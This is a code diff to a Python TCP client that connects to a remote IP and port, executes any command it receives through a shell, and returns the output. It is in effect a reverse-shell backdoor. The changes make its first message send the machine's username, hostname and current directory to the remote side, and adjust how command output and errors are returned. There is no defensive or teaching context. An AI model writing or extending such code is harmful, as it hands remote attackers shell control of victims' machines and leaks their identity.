@@ -4,6 +4,7 @@ import subprocess
 import os
 import sys
 import time
+import platform
 from colorama import Fore, init
 from typing import Literal
 import json
@@ -29,7 +30,17 @@ class TCPClient:
     def listen(self) -> None:
         try:
             self.__socket.connect((self._IP, self._PORT))
-            self.__socket.send(f"pwd {os.getcwd()}".encode())
+            current_dir = os.getcwd()
+            username = os.getlogin()
+            hostname = socket.gethostname()
+            
+            json_data = json.dumps({
+                "pwd": current_dir,
+                "username": username,
+                "hostname": hostname
+            })
+            
+            self.__socket.send(f"x-t{json_data}".encode())
             print(GREEN_MESSAGE % ("*", "Connection Successful",
                                    f"""    {self._IP}:{self._PORT}\n    http://{self._IP}:{self._PORT}"""))
 
@@ -89,12 +100,17 @@ class TCPClient:
             self.__sendMessage(os.getcwd())
             return
         process = subprocess.Popen(
-            response, shell=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
+            response, shell=True, stdin=subprocess.PIPE, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
         output, error = process.communicate()
+        process.stdin.close()
+        process.stdout.close()
+        process.stderr.close()
         if output != b'':
             self.__sendMessage(output.decode())
-        else:
+        elif error != b'':
             self.__sendMessage(f"{Fore.LIGHTRED_EX}{error.decode()}")
+        else:
+            self.__sendMessage("  ")
 
     def __sendMessage(self, string: str):
         bytes_sent = self.__socket.send(string.encode('utf-8'))
